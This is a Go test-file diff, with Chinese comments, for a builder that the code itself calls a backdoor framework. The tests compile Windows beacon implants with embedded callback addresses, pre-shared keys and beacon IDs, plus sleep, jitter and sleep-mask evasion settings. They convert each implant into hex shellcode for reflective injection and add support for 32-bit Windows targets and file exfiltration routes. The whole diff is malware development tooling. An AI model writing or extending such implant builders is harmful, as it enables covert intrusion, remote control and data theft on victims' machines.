@@ -5,6 +5,7 @@ import (
 	"crypto/sha256"
 	"debug/pe"
 	"encoding/base64"
+	"encoding/binary"
 	"encoding/hex"
 	"encoding/json"
 	"os"
@@ -13,6 +14,7 @@ import (
 	"testing"
 
 	pb "xuantong/sdk/proto"
+	"xuantong/sdk/routes"
 	"xuantong/sdk/workersdk"
 )
 
@@ -220,6 +222,125 @@ func mustDecodeBase64(t *testing.T, s string) []byte {
 	return b
 }
 
+// testFileMetaJSON 构造一份文件节点 meta_json（含 7 条数据面路由）。
+func testFileMetaJSON(t *testing.T, routeList []string) string {
+	t.Helper()
+	meta := workersdk.FileMeta{
+		APIAddr:          "127.0.0.1:27002",
+		PublicAddrAPI:    "192.168.178.155:27002",
+		PublicAddrBeacon: "192.168.178.155:27003",
+		Routes:           routeList,
+	}
+	raw, err := json.Marshal(meta)
+	if err != nil {
+		t.Fatalf("序列化 FileMeta 失败：%v", err)
+	}
+	return string(raw)
+}
+
+// TestFileNodeConfigFromMeta 守护 file_node 路由提取：按下标 1/2 取插件拉取与
+// 文件回传路由；缺路由/非法 meta_json 必须报错，不能生成降级载荷。
+func TestFileNodeConfigFromMeta(t *testing.T) {
+	routeList := []string{
+		"/pre/r0-pull", "/pre/r1-plugin", "/pre/r2-push",
+		"/pre/r3-http-pull", "/pre/r4-http-push", "/pre/r5-stage", "/pre/r6",
+	}
+	fn, err := fileNodeConfigFromMeta(testFileMetaJSON(t, routeList))
+	if err != nil {
+		t.Fatalf("解析合法 meta_json 失败：%v", err)
+	}
+	if fn.PluginRoute != routeList[routes.IdxPluginPull] {
+		t.Fatalf("plugin_route 取错下标：want=%q got=%q", routeList[routes.IdxPluginPull], fn.PluginRoute)
+	}
+	if fn.PushRoute != routeList[routes.IdxPush] {
+		t.Fatalf("push_route 取错下标：want=%q got=%q", routeList[routes.IdxPush], fn.PushRoute)
+	}
+
+	// 路由两侧空白应当被清理（与后门侧 TrimSpace 口径一致）。
+	padded := append([]string(nil), routeList...)
+	padded[routes.IdxPluginPull] = "  " + routeList[routes.IdxPluginPull] + "  "
+	fn, err = fileNodeConfigFromMeta(testFileMetaJSON(t, padded))
+	if err != nil || fn.PluginRoute != routeList[routes.IdxPluginPull] {
+		t.Fatalf("路由空白未被清理：%+v err=%v", fn, err)
+	}
+
+	badCases := []struct {
+		name string
+		raw  string
+		want string
+	}{
+		{"非法 JSON", "{not-json", "meta_json 非法"},
+		{"路由不足", testFileMetaJSON(t, routeList[:2]), "路由不足"},
+		{"插件路由为空", testFileMetaJSON(t, []string{"/p/r0", "", "/p/r2"}), "插件拉取路由"},
+		{"回传路由为空", testFileMetaJSON(t, []string{"/p/r0", "/p/r1", " "}), "文件回传路由"},
+	}
+	for _, c := range badCases {
+		if _, err := fileNodeConfigFromMeta(c.raw); err == nil || !strings.Contains(err.Error(), c.want) {
+			t.Fatalf("%s：应报含 %q 的错误，实际 %v", c.name, c.want, err)
+		}
+	}
+}
+
+// TestBuildLeafConfig 守护生成配置的完整性与默认值：file_node 路由、sleep/
+// jitter/启动延迟/睡眠混淆默认值必须与手工 beacon.json 对齐。
+func TestBuildLeafConfig(t *testing.T) {
+	routeList := []string{
+		"/pre/r0-pull", "/pre/r1-plugin", "/pre/r2-push",
+		"/pre/r3-http-pull", "/pre/r4-http-push", "/pre/r5-stage", "/pre/r6",
+	}
+	metaJSON := testFileMetaJSON(t, routeList)
+	base := leafConfig{
+		PSK:          strings.Repeat("ab", 32),
+		ListenerAddr: "10.0.0.9:27901",
+	}
+	cfg, err := buildLeafConfig(base, metaJSON, true)
+	if err != nil {
+		t.Fatalf("组装生成配置失败：%v", err)
+	}
+	if cfg.SleepSeconds != builderDefaultSleepSeconds ||
+		cfg.JitterPercent != builderDefaultJitterPercent ||
+		cfg.StartupDelaySeconds != builderDefaultStartupDelaySeconds ||
+		cfg.SleepMaskHeap != builderDefaultSleepMaskHeap {
+		t.Fatalf("默认运行参数不完整：%+v", cfg)
+	}
+	if cfg.FileNode.PluginRoute != routeList[routes.IdxPluginPull] ||
+		cfg.FileNode.PushRoute != routeList[routes.IdxPush] {
+		t.Fatalf("file_node 路由未注入：%+v", cfg.FileNode)
+	}
+	// 显式值必须保留（不能被默认值覆盖）。
+	custom := base
+	custom.SleepSeconds = 9
+	custom.JitterPercent = 7
+	custom.StartupDelaySeconds = 11
+	custom.SleepMaskHeap = "needles"
+	cfg, err = buildLeafConfig(custom, metaJSON, true)
+	if err != nil {
+		t.Fatalf("组装显式配置失败：%v", err)
+	}
+	if cfg.SleepSeconds != 9 || cfg.JitterPercent != 7 || cfg.StartupDelaySeconds != 11 || cfg.SleepMaskHeap != "needles" {
+		t.Fatalf("显式配置被默认值覆盖：%+v", cfg)
+	}
+
+	// 需要文件面路由的载荷：缺 meta_json / 非法 meta_json 都必须拒绝。
+	if _, err := buildLeafConfig(base, "", true); err == nil || !strings.Contains(err.Error(), "file_meta_json") {
+		t.Fatalf("缺 file_meta_json 应当拒绝：%v", err)
+	}
+	if _, err := buildLeafConfig(base, "{bad", true); err == nil {
+		t.Fatal("非法 file_meta_json 应当拒绝")
+	}
+	// stager 等不接文件面的路径：无路由也允许生成，但默认运行参数仍要补齐。
+	cfg, err = buildLeafConfig(base, "", false)
+	if err != nil {
+		t.Fatalf("不要求文件路由时不应失败：%v", err)
+	}
+	if cfg.FileNode.PluginRoute != "" || cfg.FileNode.PushRoute != "" {
+		t.Fatalf("无 meta_json 时不应凭空产生 file_node 路由：%+v", cfg.FileNode)
+	}
+	if cfg.JitterPercent != builderDefaultJitterPercent {
+		t.Fatalf("stager 配置也应带默认 jitter：%+v", cfg)
+	}
+}
+
 // TestGorootOfResolvesSymlink 守护 GOROOT 推导：工具链常被装成
 // <root>/bin/go 的软链（/usr/local/bin/go → /usr/local/go/bin/go），
 // 不解析软链会把 GOROOT 算错，编译时所有标准库都报 "not in GOROOT"。
@@ -363,44 +484,66 @@ func findPayloadOption(section *pb.BuilderSection, value string) *pb.BuilderOpti
 }
 
 // TestBuilderMenuShellcodeOption 校验注入/克隆载荷（windows_shellcode）的菜单口径：
-// 仅 windows/amd64 目标可用；其它目标置灰且给出可读原因。
+// windows/amd64 与 windows/386（x64/x86）目标可用；非 Windows 与 arm64 等其它
+// 目标置灰且给出可读原因。
 func TestBuilderMenuShellcodeOption(t *testing.T) {
 	b := newPayloadBuilder(builderConfig{
 		BeaconSrc: testBeaconSrc(t),
 		WorkDir:   t.TempDir(),
 	}, strings.Repeat("ab", 32), "10.0.0.9:27901")
 
-	win, err := b.menu("windows", "amd64")
-	if err != nil {
-		t.Fatalf("取 windows 菜单失败：%v", err)
-	}
-	if err := workersdk.ValidateBuilderMenu(win); err != nil {
-		t.Fatalf("windows 菜单不合规：%v", err)
-	}
-	opt := findPayloadOption(win.GetPayloadGeneration(), payloadWindowsShellcode)
-	if opt == nil {
-		t.Fatalf("菜单里没有 %s 选项", payloadWindowsShellcode)
-	}
-	if !opt.GetEnabled() {
-		t.Fatalf("windows/amd64 目标必须启用注入载荷：%+v", opt)
+	// windows/amd64 与 windows/386 都必须启用，且 Help 写明两种目标架构。
+	for _, arch := range []string{"amd64", "386"} {
+		menu, err := b.menu("windows", arch)
+		if err != nil {
+			t.Fatalf("取 windows/%s 菜单失败：%v", arch, err)
+		}
+		if err := workersdk.ValidateBuilderMenu(menu); err != nil {
+			t.Fatalf("windows/%s 菜单不合规：%v", arch, err)
+		}
+		opt := findPayloadOption(menu.GetPayloadGeneration(), payloadWindowsShellcode)
+		if opt == nil {
+			t.Fatalf("windows/%s 菜单里没有 %s 选项", arch, payloadWindowsShellcode)
+		}
+		if !opt.GetEnabled() {
+			t.Fatalf("windows/%s 目标必须启用注入载荷：%+v（原因：%s）", arch, opt, opt.GetDisabledReason())
+		}
+		if opt.GetDisabledReason() != "" {
+			t.Fatalf("已启用的 windows/%s 注入载荷不应带 disabled_reason：%q", arch, opt.GetDisabledReason())
+		}
+		if !strings.Contains(opt.GetHelp(), "windows/amd64") || !strings.Contains(opt.GetHelp(), "windows/386") {
+			t.Fatalf("windows/%s 注入载荷 Help 应说明 x64/x86 两种目标：%q", arch, opt.GetHelp())
+		}
 	}
 
-	linuxMenu, err := b.menu("linux", "amd64")
-	if err != nil {
-		t.Fatalf("取 linux 菜单失败：%v", err)
-	}
-	if err := workersdk.ValidateBuilderMenu(linuxMenu); err != nil {
-		t.Fatalf("linux 菜单不合规：%v", err)
-	}
-	opt = findPayloadOption(linuxMenu.GetPayloadGeneration(), payloadWindowsShellcode)
-	if opt == nil {
-		t.Fatalf("菜单里没有 %s 选项", payloadWindowsShellcode)
-	}
-	if opt.GetEnabled() {
-		t.Fatal("非 windows/amd64 目标不应启用注入载荷")
-	}
-	if opt.GetDisabledReason() == "" {
-		t.Fatal("置灰的选项必须给出可读原因")
+	// 非 Windows 与 Windows/arm64 目标必须置灰，并给出说明支持范围的 reason。
+	for _, c := range []struct{ os, arch string }{
+		{"linux", "amd64"},
+		{"linux", "386"},
+		{"windows", "arm64"},
+	} {
+		menu, err := b.menu(c.os, c.arch)
+		if err != nil {
+			t.Fatalf("取 %s/%s 菜单失败：%v", c.os, c.arch, err)
+		}
+		if err := workersdk.ValidateBuilderMenu(menu); err != nil {
+			t.Fatalf("%s/%s 菜单不合规：%v", c.os, c.arch, err)
+		}
+		opt := findPayloadOption(menu.GetPayloadGeneration(), payloadWindowsShellcode)
+		if opt == nil {
+			t.Fatalf("%s/%s 菜单里没有 %s 选项", c.os, c.arch, payloadWindowsShellcode)
+		}
+		if opt.GetEnabled() {
+			t.Fatalf("%s/%s 目标不应启用注入载荷", c.os, c.arch)
+		}
+		if opt.GetDisabledReason() == "" {
+			t.Fatalf("%s/%s 置灰的选项必须给出可读原因", c.os, c.arch)
+		}
+		if !strings.Contains(opt.GetDisabledReason(), "windows/amd64") ||
+			!strings.Contains(opt.GetDisabledReason(), "windows/386") {
+			t.Fatalf("%s/%s 的 disabled_reason 应说明支持范围（windows/amd64 与 windows/386）：%q",
+				c.os, c.arch, opt.GetDisabledReason())
+		}
 	}
 }
 
@@ -442,6 +585,17 @@ func TestGenerateWindowsShellcodeRejects(t *testing.T) {
 		t.Fatalf("拒绝原因应指明载荷类型：%q", rsp.GetMessage())
 	}
 
+	// 不支持的 Windows 架构（arm64）：菜单项置灰，同样在菜单校验阶段被拒。
+	req = base()
+	req.Arch = "arm64"
+	rsp, _ = impl.GeneratePayload(ctx, req)
+	if rsp.GetOk() {
+		t.Fatal("windows/arm64 目标不应生成注入载荷")
+	}
+	if !strings.Contains(rsp.GetMessage(), payloadWindowsShellcode) {
+		t.Fatalf("拒绝原因应指明载荷类型：%q", rsp.GetMessage())
+	}
+
 	// 缺常驻推送凭据：注入依赖那一份对象，必须拒绝。
 	req = base()
 	req.PushGrants.ShellcodeCredential = ""
@@ -451,6 +605,19 @@ func TestGenerateWindowsShellcodeRejects(t *testing.T) {
 	}
 	if !strings.Contains(rsp.GetMessage(), "shellcode_credential") {
 		t.Fatalf("拒绝原因应指明缺少的凭据：%q", rsp.GetMessage())
+	}
+
+	// windows/386 目标必须通过菜单与目标校验，走到后续凭据检查（证明 386 未被
+	// 误判为不支持）；此时缺凭据，拒绝原因应是 shellcode_credential 而不是载荷类型。
+	req = base()
+	req.Arch = "386"
+	req.PushGrants.ShellcodeCredential = ""
+	rsp, _ = impl.GeneratePayload(ctx, req)
+	if rsp.GetOk() {
+		t.Fatal("windows/386 缺 shellcode 推送凭据同样应当被拒绝")
+	}
+	if !strings.Contains(rsp.GetMessage(), "shellcode_credential") {
+		t.Fatalf("windows/386 应通过目标校验并报告缺凭据，实际：%q", rsp.GetMessage())
 	}
 
 	// 缺回连地址：注入实例连不上监听器，编译前就该拒绝。
@@ -464,11 +631,86 @@ func TestGenerateWindowsShellcodeRejects(t *testing.T) {
 	if !strings.Contains(rsp.GetMessage(), "public_addr") {
 		t.Fatalf("拒绝原因应指明回连地址：%q", rsp.GetMessage())
 	}
+
+	// 缺 file_meta_json：注入载荷里没有 file_node 路由，插件/文件面会不可用，
+	// 必须在生成阶段拒绝（不能产出“能上线但插件不可用”的载荷）。
+	svc.builder = newPayloadBuilder(builderConfig{
+		BeaconSrc: testBeaconSrc(t), WorkDir: t.TempDir(),
+	}, strings.Repeat("ab", 32), "10.0.0.9:27901")
+	rsp, _ = impl.GeneratePayload(ctx, base())
+	if rsp.GetOk() {
+		t.Fatal("缺 file_meta_json 应当被拒绝")
+	}
+	if !strings.Contains(rsp.GetMessage(), "file_meta_json") {
+		t.Fatalf("拒绝原因应指明 file_meta_json：%q", rsp.GetMessage())
+	}
+
+	// windows/386 同样应通过目标/凭据校验，在缺 file_meta_json 时被拒（证明 386
+	// 不会在编译前被误判；真正编译链路见 TestBuildWindowsShellcodeProducesHex/386）。
+	req = base()
+	req.Arch = "386"
+	rsp, _ = impl.GeneratePayload(ctx, req)
+	if rsp.GetOk() {
+		t.Fatal("windows/386 缺 file_meta_json 应当被拒绝")
+	}
+	if !strings.Contains(rsp.GetMessage(), "file_meta_json") {
+		t.Fatalf("windows/386 应通过目标校验并报告缺 file_meta_json，实际：%q", rsp.GetMessage())
+	}
+
+	// generateWindowsShellcode 自身也校验目标平台（防绕过菜单直接调用）：
+	// 不支持的架构给出支持范围；windows/386 通过架构校验后走到回连地址检查。
+	svc.builder = newPayloadBuilder(builderConfig{
+		BeaconSrc: testBeaconSrc(t), WorkDir: t.TempDir(),
+	}, strings.Repeat("ab", 32), "")
+	for _, arch := range []string{"arm64", "mips"} {
+		direct, derr := svc.generateWindowsShellcode(ctx, &pb.GeneratePayloadReq{
+			Payload: payloadWindowsShellcode, Os: "windows", Arch: arch,
+		}, &pb.GeneratePayloadRsp{})
+		if derr != nil {
+			t.Fatalf("gRPC error 应当为 nil：%v", derr)
+		}
+		if direct.GetOk() || !strings.Contains(direct.GetMessage(), "windows/amd64") ||
+			!strings.Contains(direct.GetMessage(), "windows/386") {
+			t.Fatalf("arch=%s 应被目标校验拒绝并说明支持范围：%+v", arch, direct)
+		}
+	}
+	direct, derr := svc.generateWindowsShellcode(ctx, &pb.GeneratePayloadReq{
+		Payload: payloadWindowsShellcode, Os: "windows", Arch: "386",
+	}, &pb.GeneratePayloadRsp{})
+	if derr != nil {
+		t.Fatalf("gRPC error 应当为 nil：%v", derr)
+	}
+	if direct.GetOk() || !strings.Contains(direct.GetMessage(), "public_addr") {
+		t.Fatalf("windows/386 应通过架构校验并报告缺回连地址：%+v", direct)
+	}
+}
+
+// TestShellcodeMetaExtra 校验注入载荷推送元数据的架构段跟随实际 targetArch
+// （平台口径 operator|arch|beacon_id；386 载荷不能标成 amd64）。
+func TestShellcodeMetaExtra(t *testing.T) {
+	cases := []struct {
+		operator string
+		arch     string
+		beaconID string
+		want     string
+	}{
+		{"alice", "amd64", "abc123", "alice|amd64|abc123"},
+		{"alice", "386", "abc123", "alice|386|abc123"},
+		{" alice ", "386", "abc123", "alice|386|abc123"},
+		{"", "386", "abc123", "|386|abc123"},
+	}
+	for _, c := range cases {
+		if got := shellcodeMetaExtra(c.operator, c.arch, c.beaconID); got != c.want {
+			t.Errorf("shellcodeMetaExtra(%q, %q, %q)=%q，期望 %q",
+				c.operator, c.arch, c.beaconID, got, c.want)
+		}
+	}
 }
 
 // TestBuildWindowsShellcodeProducesHex 校验注入载荷的真实生成链路：
-// 编译 windows/amd64 后门（内嵌回连地址/PSK/独立 beacon_id）→ 整份 PE 映像转
-// hex 文本（后门取件时按 sha256 校验、解码后按 PE 反射加载的就是这份数据）。
+// 分别编译 windows/amd64 与 windows/386 后门（内嵌回连地址/PSK/独立 beacon_id）→
+// 整份 PE 映像转 hex 文本（后门取件时按 sha256 校验、解码后按 PE 反射加载的就是
+// 这份数据），并校验产物是目标架构 PE（x64=PE32+ / x86=PE32，386 不能误编成 amd64）。
 //
 // 需要后门源码树与 Go 工具链，缺一即跳过；-short 模式也跳过（真实编译较慢）。
 func TestBuildWindowsShellcodeProducesHex(t *testing.T) {
@@ -480,52 +722,120 @@ func TestBuildWindowsShellcodeProducesHex(t *testing.T) {
 		WorkDir:   t.TempDir(),
 	}, strings.Repeat("ab", 32), "10.0.0.9:27901")
 	beaconID := strings.Repeat("12", 16)
-	leaf := &leafConfig{
+	routeList := []string{
+		"/pre/r0-pull", "/pre/r1-plugin", "/pre/r2-push",
+		"/pre/r3-http-pull", "/pre/r4-http-push", "/pre/r5-stage", "/pre/r6",
+	}
+	leaf, err := buildLeafConfig(leafConfig{
 		PSK:          strings.Repeat("ef", 32),
 		ListenerAddr: "10.0.0.9:27901",
 		BeaconID:     beaconID,
-	}
-	built, err := b.compile(context.Background(), "windows", "amd64", []string{compileTrimpath}, leaf)
+	}, testFileMetaJSON(t, routeList), true)
 	if err != nil {
-		t.Fatalf("编译 windows 后门失败：%v", err)
-	}
-	defer os.RemoveAll(built.dir)
-
-	// 注入的配置里必须带独立 beacon_id：否则注入实例与在跑后门同 id。
-	raw, err := os.ReadFile(built.path)
-	if err != nil {
-		t.Fatalf("读取编译产物失败：%v", err)
-	}
-	blob, _ := json.Marshal(leaf)
-	if !strings.Contains(string(raw), base64.StdEncoding.EncodeToString(blob)) {
-		t.Fatal("编译产物里没有注入的配置（beacon_id / listener_addr）")
+		t.Fatalf("组装注入载荷配置失败：%v", err)
 	}
 
-	sc, err := buildWindowsShellcode(built.path)
-	if err != nil {
-		t.Fatalf("生成注入载荷失败：%v", err)
+	for _, c := range []struct {
+		arch    string
+		machine uint16
+	}{
+		{"amd64", pe.IMAGE_FILE_MACHINE_AMD64},
+		{"386", pe.IMAGE_FILE_MACHINE_I386},
+	} {
+		t.Run(c.arch, func(t *testing.T) {
+			built, err := b.compile(context.Background(), "windows", c.arch, []string{compileTrimpath}, leaf)
+			if err != nil {
+				t.Fatalf("编译 windows/%s 后门失败：%v", c.arch, err)
+			}
+			defer os.RemoveAll(built.dir)
+			if built.filename != "xt-beacon-windows-"+c.arch+".exe" {
+				t.Fatalf("产物文件名不符：%q", built.filename)
+			}
+			// 386 与 amd64 一样默认 GUI 子系统（无黑窗）；可选头类型由 debug/pe 区分。
+			if sub := peSubsystem(t, built.path); sub != peSubsystemWindowsGUI {
+				t.Fatalf("windows/%s 产物子系统=%d，期望 GUI=%d", c.arch, sub, peSubsystemWindowsGUI)
+			}
+
+			raw, err := os.ReadFile(built.path)
+			if err != nil {
+				t.Fatalf("读取编译产物失败：%v", err)
+			}
+			// 编译产物本身必须是目标架构 PE（386 不能误编成 amd64）。
+			if got := peMachineOfBytes(t, raw); got != c.machine {
+				t.Fatalf("编译产物 Machine=0x%X，期望 0x%X", got, c.machine)
+			}
+
+			// 注入的配置里必须带独立 beacon_id：否则注入实例与在跑后门同 id。
+			blob, _ := json.Marshal(leaf)
+			encodedCfg := base64.StdEncoding.EncodeToString(blob)
+			if !strings.Contains(string(raw), encodedCfg) {
+				t.Fatal("编译产物里没有注入的配置（beacon_id / listener_addr）")
+			}
+			// 解回 JSON，确认注入配置与手工 beacon.json 等价：file_node 路由与运行参数
+			// 都在（这正是“注入实例插件不可用”的根因修复点）。
+			var decodedCfg map[string]any
+			if err := json.Unmarshal(mustDecodeBase64(t, encodedCfg), &decodedCfg); err != nil {
+				t.Fatalf("注入配置不是合法 JSON：%v", err)
+			}
+			fn, ok := decodedCfg["file_node"].(map[string]any)
+			if !ok {
+				t.Fatalf("注入配置里没有 file_node：%v", decodedCfg)
+			}
+			if fn["plugin_route"] != routeList[routes.IdxPluginPull] ||
+				fn["push_route"] != routeList[routes.IdxPush] {
+				t.Fatalf("注入配置里的 file_node 路由不对：%v", fn)
+			}
+			if decodedCfg["jitter_percent"] != float64(builderDefaultJitterPercent) ||
+				decodedCfg["sleep_seconds"] != float64(builderDefaultSleepSeconds) ||
+				decodedCfg["startup_delay_seconds"] != float64(builderDefaultStartupDelaySeconds) ||
+				decodedCfg["sleep_mask_heap"] != builderDefaultSleepMaskHeap {
+				t.Fatalf("注入配置缺少运行默认值：%v", decodedCfg)
+			}
+
+			sc, err := buildWindowsShellcode(built.path)
+			if err != nil {
+				t.Fatalf("生成注入载荷失败：%v", err)
+			}
+			if !strings.HasSuffix(sc.filename, ".hex") {
+				t.Fatalf("产物文件名不符：%q", sc.filename)
+			}
+			if sc.sizeBytes != int64(len(sc.data)) || sc.sizeBytes < 1024 {
+				t.Fatalf("产物大小不自洽：sizeBytes=%d len(data)=%d", sc.sizeBytes, len(sc.data))
+			}
+			sum := sha256.Sum256(sc.data)
+			if hex.EncodeToString(sum[:]) != sc.sha256 {
+				t.Fatal("产物 sha256 与内容不一致")
+			}
+			decoded, err := hex.DecodeString(string(sc.data))
+			if err != nil || len(decoded) == 0 {
+				t.Fatalf("产物不是合法 hex 文本：%v len=%d", err, len(decoded))
+			}
+			// 注入载荷是整份 PE 映像的 hex 文本：解码后必须是 MZ 开头且架构正确。
+			if len(decoded) < 2 || decoded[0] != 'M' || decoded[1] != 'Z' {
+				t.Fatal("注入载荷解码后不是 PE 映像（MZ 头缺失）")
+			}
+			if got := peMachineOfBytes(t, decoded); got != c.machine {
+				t.Fatalf("注入载荷解码后 Machine=0x%X，期望 0x%X", got, c.machine)
+			}
+			if !strings.Contains(string(decoded), encodedCfg) {
+				t.Fatal("注入载荷里没有编译期配置")
+			}
+		})
 	}
-	if !strings.HasSuffix(sc.filename, ".hex") {
-		t.Fatalf("产物文件名不符：%q", sc.filename)
+}
+
+// peMachineOfBytes 读取 PE 映像（文件字节或整份内存映像）COFF 头的 Machine 字段。
+// 只解析 MZ + e_lfanew + PE 签名，不依赖节表，因此对 hex 解码后的内存映像同样适用。
+func peMachineOfBytes(t *testing.T, raw []byte) uint16 {
+	t.Helper()
+	if len(raw) < 0x40 || raw[0] != 'M' || raw[1] != 'Z' {
+		t.Fatalf("不是 PE 映像（缺 MZ 头，len=%d）", len(raw))
 	}
-	if sc.sizeBytes != int64(len(sc.data)) || sc.sizeBytes < 1024 {
-		t.Fatalf("产物大小不自洽：sizeBytes=%d len(data)=%d", sc.sizeBytes, len(sc.data))
+	lfanew := int(binary.LittleEndian.Uint32(raw[0x3c:0x40]))
+	if lfanew < 0 || lfanew+6 > len(raw) || string(raw[lfanew:lfanew+4]) != "PE\x00\x00" {
+		t.Fatalf("PE 头非法（lfanew=%d，len=%d）", lfanew, len(raw))
 	}
-	sum := sha256.Sum256(sc.data)
-	if hex.EncodeToString(sum[:]) != sc.sha256 {
-		t.Fatal("产物 sha256 与内容不一致")
-	}
-	decoded, err := hex.DecodeString(string(sc.data))
-	if err != nil || len(decoded) == 0 {
-		t.Fatalf("产物不是合法 hex 文本：%v len=%d", err, len(decoded))
-	}
-	// 注入载荷是整份 PE 映像的 hex 文本：解码后必须是 MZ 开头。
-	if len(decoded) < 2 || decoded[0] != 'M' || decoded[1] != 'Z' {
-		t.Fatal("注入载荷解码后不是 PE 映像（MZ 头缺失）")
-	}
-	if !strings.Contains(string(decoded), base64.StdEncoding.EncodeToString(blob)) {
-		t.Fatal("注入载荷里没有编译期配置")
-	}
+	return binary.LittleEndian.Uint16(raw[lfanew+4 : lfanew+6])
 }
 
 // TestBuildLDFlagsWindowsGUI 守护：Windows 目标默认使用 GUI 子系统（无控制台
